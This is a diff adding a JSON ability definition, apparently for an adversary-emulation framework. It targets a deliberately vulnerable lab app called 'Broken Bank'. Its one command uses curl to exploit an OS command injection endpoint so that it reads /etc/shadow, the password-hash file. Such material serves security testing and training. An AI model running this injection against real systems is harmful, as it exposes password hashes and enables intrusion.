@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "9498bafc-2c1f-48d7-b7db-54b4a57e40ea",
+    "tactic":  "execution",
+    "technique_name":  "Command and Scripting Interpreter",
+    "technique_id":  "T1059",
+    "name":  "BB-TomcatCmdInject",
+    "description":  "Runtime.exec() OS command injection via /exploit-app/execute - no CVE, fully exploitable [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s \u0027http://localhost:9999/exploit-app/execute?cmd=cat+/etc/shadow+2\u003e/dev/null\u0027",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "execution"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
